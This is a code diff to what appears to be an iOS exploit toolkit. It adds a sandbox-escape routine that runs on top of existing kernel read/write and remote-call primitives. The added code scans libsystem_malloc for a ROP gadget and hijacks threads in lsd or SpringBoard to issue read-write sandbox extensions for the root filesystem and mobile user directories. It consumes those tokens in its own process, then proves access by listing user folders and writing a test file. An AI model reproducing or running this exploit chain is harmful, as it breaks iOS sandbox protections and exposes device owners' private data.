@@ -5,7 +5,12 @@
 #import "krw_private.h"
 
 #import <dlfcn.h>
+#import <dirent.h>
+#import <mach-o/loader.h>
+#import <fcntl.h>
 #import <errno.h>
+#include <sys/stat.h>
+#include <sys/types.h>
 #import <mach-o/dyld.h>
 #import <mach/arm/thread_status.h>
 #import <mach/mach.h>
@@ -729,7 +734,187 @@ static BOOL RCDuoRunOverlay(RCDuoAddressSpace* space, uint64_t targetThread, uin
     RCLog(logger, @"RC DUO CALL overlay=PASS window=0x%016llx icon=bouncing-terminus", window);
     return YES;
 }
-static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
+
+static uint64_t RCDuoFindLdrX0RetGadget(NSError** error) {
+    void* mallocSym = dlsym(RTLD_DEFAULT, "malloc");
+    Dl_info info = {0};
+    if (!mallocSym || !dladdr(mallocSym, &info) || !info.dli_fbase) {
+        (void)RCFail(error, 201, @"could not locate malloc image for gadget scan");
+        return 0;
+    }
+    uintptr_t base = (uintptr_t)info.dli_fbase;
+    const struct mach_header_64* mh = (const struct mach_header_64*)base;
+    if (mh->magic != MH_MAGIC_64) {
+        (void)RCFail(error, 202, @"gadget scan base is not a 64-bit Mach-O");
+        return 0;
+    }
+    uint8_t* cmd = (uint8_t*)mh + sizeof(struct mach_header_64);
+    size_t scanSize = 0;
+    for (uint32_t i = 0; i < mh->ncmds; ++i) {
+        const struct load_command* lc = (const struct load_command*)cmd;
+        if (lc->cmd == LC_SEGMENT_64) {
+            const struct segment_command_64* seg = (const struct segment_command_64*)cmd;
+            if (memcmp(seg->segname, "__TEXT", 6) == 0) {
+                scanSize = (size_t)seg->vmsize;
+                break;
+            }
+        }
+        cmd += lc->cmdsize;
+    }
+    if (!base || scanSize < 0x100 || scanSize > 0x2000000) {
+        (void)RCFail(error, 203, @"invalid __TEXT range for gadget scan");
+        return 0;
+    }
+    const uint8_t pattern[8] = {0x00, 0x00, 0x40, 0xf9, 0xc0, 0x03, 0x5f, 0xd6}; // ldr x0, [x0]; ret
+    const uint8_t* p = (const uint8_t*)base;
+    for (size_t off = 0; off + sizeof(pattern) <= scanSize; off += 4) {
+        if (memcmp(p + off, pattern, sizeof(pattern)) == 0) {
+            return (uint64_t)(uintptr_t)(p + off);
+        }
+    }
+    (void)RCFail(error, 204, @"ldr x0,[x0]; ret gadget not found in libsystem_malloc");
+    return 0;
+}
+
+static BOOL RCDuoWriteRemoteBytes(RCDuoAddressSpace* space, uint64_t targetThread, uint64_t targetOriginalOptions, mach_port_t exceptionPort,
+                                  RCDuoExceptionMessage* pending, BOOL* pendingActive, uint64_t setjmpFn, uint64_t remoteDst, const void* data, size_t len,
+                                  NSError** error, NSString* label) {
+    const uint8_t* bytes = (const uint8_t*)data;
+    for (size_t offset = 0; offset < len; offset += 80) {
+        uint64_t savedRegisters[10] = {0};
+        size_t amount = MIN((size_t)80, len - offset);
+        memcpy(savedRegisters, bytes + offset, amount);
+        uint64_t arguments[1] = {remoteDst + offset};
+        if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, arguments, 1, savedRegisters, 10, NULL, error, label))
+            return NO;
+    }
+    return YES;
+}
+
+static BOOL RCDuoReadRemoteBytes(RCDuoAddressSpace* space, uint64_t targetThread, uint64_t targetOriginalOptions, mach_port_t exceptionPort,
+                                 RCDuoExceptionMessage* pending, BOOL* pendingActive, uint64_t ldrGadget, uint64_t remoteSrc, void* out, size_t len,
+                                 NSError** error, NSString* label) {
+    uint8_t* dst = (uint8_t*)out;
+    for (size_t off = 0; off < len; off += 8) {
+        uint64_t arguments[1] = {remoteSrc + off};
+        uint64_t val = 0;
+        if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, ldrGadget, arguments, 1, NULL, 0, &val, error, label))
+            return NO;
+        size_t remain = len - off;
+        memcpy(dst + off, &val, MIN((size_t)8, remain));
+    }
+    return YES;
+}
+
+static BOOL RCDuoRunSandboxExtension(RCDuoAddressSpace* space, uint64_t targetThread, uint64_t targetOriginalOptions, mach_port_t exceptionPort,
+                                     RCDuoExceptionMessage* pending, BOOL* pendingActive, const char* targetName, krw_log_block_t logger, NSError** error) {
+    dlopen("/usr/lib/system/libsystem_sandbox.dylib", RTLD_NOW | RTLD_GLOBAL);
+    uint64_t issueFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "sandbox_extension_issue_file");
+    uint64_t setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "setjmp");
+    if (!setjmpFn) setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "_setjmp");
+    uint64_t mallocFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "malloc");
+    typedef int64_t (*ConsumeFn)(const char*);
+    ConsumeFn consumeFn = (ConsumeFn)dlsym(RTLD_DEFAULT, "sandbox_extension_consume");
+    uint64_t ldrGadget = RCDuoFindLdrX0RetGadget(error);
+    if (!issueFn || !setjmpFn || !mallocFn || !consumeFn || !ldrGadget) {
+        return RCFail(error, 205, [NSString stringWithFormat:@"sandbox escape symbols unavailable issue=%llx consume=%p ldr=%llx", issueFn, consumeFn, ldrGadget]);
+    }
+    RCLog(logger, @"SBX HOOK target=%s issue=%llx consume=%p ldrGadget=%llx", targetName, issueFn, (void*)consumeFn, ldrGadget);
+
+    uint64_t mallocArgs[1] = {0x1000};
+    uint64_t rbuf = 0;
+    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, mallocFn, mallocArgs, 1, NULL, 0, &rbuf, error, @"sbx-malloc") || !rbuf)
+        return RCFail(error, 206, @"remote malloc failed for sandbox strings");
+
+    char extClass[] = "com.apple.app-sandbox.read-write";
+    const char* extAddr = (const char*)(uintptr_t)rbuf;
+    if (!RCDuoWriteRemoteBytes(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, rbuf, extClass, sizeof(extClass), error, @"sbx-write-class"))
+        return NO;
+
+    const char* paths[] = {
+        "/",
+        "/private/var/mobile/Library",
+        "/private/var/mobile/Media",
+    };
+    int consumedCount = 0;
+    for (NSUInteger pi = 0; pi < sizeof(paths)/sizeof(paths[0]); ++pi) {
+        uint64_t pathAddr = rbuf + 0x100 + (uint64_t)pi * 0x100;
+        const char* path = paths[pi];
+        if (!RCDuoWriteRemoteBytes(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, pathAddr, path, strlen(path) + 1, error, @"sbx-write-path"))
+            return NO;
+        uint64_t callArgs[4] = {(uint64_t)(uintptr_t)extAddr, pathAddr, 0, 0};
+        uint64_t tokenAddr = 0;
+        if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, issueFn, callArgs, 4, NULL, 0, &tokenAddr, error, @"sbx-issue")) {
+            RCLog(logger, @"SBX ISSUE dispatch returned NO error=%@", error ? (*error).localizedDescription : nil);
+            return NO;
+        }
+        RCLog(logger, @"SBX ISSUE target=%s path=%s token_ptr=0x%llx", targetName, path, tokenAddr);
+        if (!tokenAddr || tokenAddr > kDuoUserVAMask) continue;
+        char tokenStr[256] = {0};
+        if (!RCDuoReadRemoteBytes(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, ldrGadget, tokenAddr, tokenStr, 128, error, @"sbx-read-token"))
+            return NO;
+        size_t tlen = strnlen(tokenStr, sizeof(tokenStr));
+        if (tlen < 16) {
+            RCLog(logger, @"SBX TOKEN suspicious short token (len=%zu) for path=%s", tlen, path);
+            continue;
+        }
+        int64_t consumed = consumeFn(tokenStr);
+        RCLog(logger, @"SBX CONSUME path=%s len=%zu ret=%lld", path, tlen, (long long)consumed);
+        if (consumed == 1) consumedCount++;
+    }
+
+    NSString* report = [NSMutableString stringWithFormat:@"target=%s consumed=%d\n", targetName, consumedCount];
+    const char* testDirs[] = {"/private/var/mobile/Media", "/private/var/mobile/Library", "/private/var/mobile"};
+    for (int i = 0; i < 3; ++i) {
+        DIR* d = opendir(testDirs[i]);
+        if (d) {
+            int entries = 0;
+            char firstNames[512] = {0};
+            struct dirent* ent = NULL;
+            while ((ent = readdir(d)) != NULL && entries < 12) {
+                if (ent->d_name[0] == '.') continue;
+                if (entries < 6) {
+                    if (firstNames[0]) strlcat(firstNames, ", ", sizeof(firstNames));
+                    strlcat(firstNames, ent->d_name, sizeof(firstNames));
+                }
+                entries++;
+            }
+            closedir(d);
+            RCLog(logger, @"SBX FS READ DIR %s OK entries_sample=%d names=[%s]", testDirs[i], entries, firstNames);
+            [report appendFormat:@"DIR %s: OK (sample %d names: %s)\n", [NSString stringWithUTF8String:testDirs[i]], entries, [NSString stringWithUTF8String:firstNames]];
+        } else {
+            int e = errno;
+            RCLog(logger, @"SBX FS READ DIR %s FAIL errno=%d (%s)", testDirs[i], e, strerror(e));
+            [report appendFormat:@"DIR %s: FAIL errno=%d (%s)\n", [NSString stringWithUTF8String:testDirs[i]], e, [NSString stringWithUTF8String:strerror(e)]];
+        }
+    }
+    const char* probePath = "/private/var/mobile/Media/Terminus_sbx_proof.tmp";
+    int fd = open(probePath, O_WRONLY | O_CREAT | O_TRUNC, 0644);
+    if (fd >= 0) {
+        const char* msg = "sbx escape verified\n";
+        ssize_t wr = write(fd, msg, strlen(msg));
+        close(fd);
+        unlink(probePath);
+        RCLog(logger, @"SBX FS WRITE TEST %s OK (wrote %lld bytes then unlinked)", probePath, (long long)wr);
+        [report appendFormat:@"WRITE %s: OK\n", [NSString stringWithUTF8String:probePath]];
+    } else {
+        int e = errno;
+        RCLog(logger, @"SBX FS WRITE TEST %s FAIL errno=%d (%s)", probePath, e, strerror(e));
+        [report appendFormat:@"WRITE %s: FAIL errno=%d (%s)\n", [NSString stringWithUTF8String:probePath], e, [NSString stringWithUTF8String:strerror(e)]];
+    }
+    NSString* docPath = [NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES) firstObject];
+    if (docPath) {
+        NSString* outFile = [docPath stringByAppendingPathComponent:@"sbx_escape_proof.txt"];
+        [report writeToFile:outFile atomically:YES encoding:NSUTF8StringEncoding error:nil];
+    }
+    if (consumedCount <= 0) {
+        return RCFail(error, 207, @"sandbox_extension_consume returned non-1 for all attempted tokens");
+    }
+    RCLog(logger, @"SBX ESCAPE HOOK COMPLETE consumed=%d", consumedCount);
+    return YES;
+}
+
+static BOOL RCRunDuoSession(const char* targetName, BOOL runOverlay, BOOL runSbx, krw_log_block_t logger, NSError** error) {
     if (gRCDuoWorkerIOQuarantined) return RCFail(error, 2, @"a previous RemoteCall retained unsafe kernel state; reboot required");
     if (!RCDemoCurrentLayout()) return RCFail(error, 1, @"RemoteCall requires a resolved layout");
     if (!krw_info().kernelBase) return RCFail(error, 2, @"KRW is not initialized");
@@ -761,7 +946,7 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
     RCLog(logger, @"RC DUO BEGIN slide=0x%016llx", info.kernelSlide);
     pid_t springBoardPID = -1;
     selfTask = o->self_task;
-    if (!RCResolveProcByName("SpringBoard", &targetProc, &springBoardPID, &operationError)) {
+    if (!RCResolveProcByName(targetName, &targetProc, &springBoardPID, &operationError)) {
         goto cleanup;
     }
     if (!RCDemoResolveTaskForProc(targetProc, &targetTask, &targetThread, &targetTro, &targetCtid)) {
@@ -773,7 +958,7 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
                                  !RCRead32(targetTask + o->task_shared_region_slide, &targetSharedCacheSlide, &operationError, @"remote-call target shared-cache slide"))) {
         goto cleanup;
     }
-    if (RCDemoPIDForName("SpringBoard") != springBoardPID) {
+    if (RCDemoPIDForName(targetName) != springBoardPID) {
         operationError = RCError(40, @"PID hash target no longer matches live SpringBoard");
         goto cleanup;
     }
@@ -901,8 +1086,12 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
     BOOL getpidPassed = RCDuoRemoteDispatch(&addressSpace, targetThread, targetOriginalOptions, exceptionPort, &pending, &pendingActive, (uint64_t)(uintptr_t)getpidSymbol, NULL, 0, NULL, 0,
                                             &remotePID, &operationError, @"getpid");
     pid_t observedPID = (pid_t)remotePID;
-    BOOL overlayPassed =
-        getpidPassed && observedPID == springBoardPID && RCDuoRunOverlay(&addressSpace, targetThread, targetOriginalOptions, exceptionPort, &pending, &pendingActive, logger, &operationError);
+    BOOL overlayPassed = getpidPassed && observedPID == springBoardPID;
+    if (overlayPassed && runSbx) {
+        overlayPassed = RCDuoRunSandboxExtension(&addressSpace, targetThread, targetOriginalOptions, exceptionPort, &pending, &pendingActive, targetName, logger, &operationError);
+    } else if (overlayPassed && runOverlay) {
+        overlayPassed = RCDuoRunOverlay(&addressSpace, targetThread, targetOriginalOptions, exceptionPort, &pending, &pendingActive, logger, &operationError);
+    }
     if (getpidPassed && observedPID != springBoardPID && !operationError) {
         operationError = RCError(46, [NSString stringWithFormat:@"remote getpid returned %d, expected %d", observedPID, springBoardPID]);
     }
@@ -1066,9 +1255,9 @@ cleanup:
     return success;
 }
 
-BOOL krw_duo_remote_call(krw_log_block_t logger, NSError** error) {
+static BOOL RCDuoRunOneTarget(const char* targetName, BOOL runOverlay, BOOL runSbx, krw_log_block_t logger, NSError** error) {
     if (gRCDuoWorkerIO.state || !RCDuoWorkerIOConnect(&gRCDuoWorkerIO, error)) return NO;
-    BOOL passed = RCRunDuoRemoteCall(logger, error);
+    BOOL passed = RCRunDuoSession(targetName, runOverlay, runSbx, logger, error);
     if (!gRCDuoWorkerIOQuarantined) {
         if (krw_transport_quiesce(180000) == KRWStatusOK) RCDuoWorkerIOClose(&gRCDuoWorkerIO);
         if (gRCDuoWorkerIO.state) {
@@ -1076,6 +1265,25 @@ BOOL krw_duo_remote_call(krw_log_block_t logger, NSError** error) {
             if (error && !*error) *error = RCError(171, @"RemoteCall worker cleanup failed; reboot required");
             passed = NO;
         }
+    }
+    return passed;
+}
+
+BOOL krw_duo_remote_call(krw_log_block_t logger, NSError** error) {
+    return RCDuoRunOneTarget("SpringBoard", YES, NO, logger, error);
+}
+
+BOOL krw_duo_sbx_escape(krw_log_block_t logger, NSError** error) {
+    NSError* firstErr = nil;
+    BOOL passed = RCDuoRunOneTarget("lsd", NO, YES, logger, &firstErr);
+    if (passed) return YES;
+    RCLog(logger, @"SBX lsd attempt returned NO err=%@ quarantined=%d", firstErr.localizedDescription ?: @"unknown", gRCDuoWorkerIOQuarantined);
+    if (!gRCDuoWorkerIOQuarantined) {
+        passed = RCDuoRunOneTarget("SpringBoard", NO, YES, logger, error);
+        if (passed) return YES;
+        if (error && !*error) *error = firstErr;
+    } else if (error) {
+        *error = firstErr;
     }
     return passed;
 }
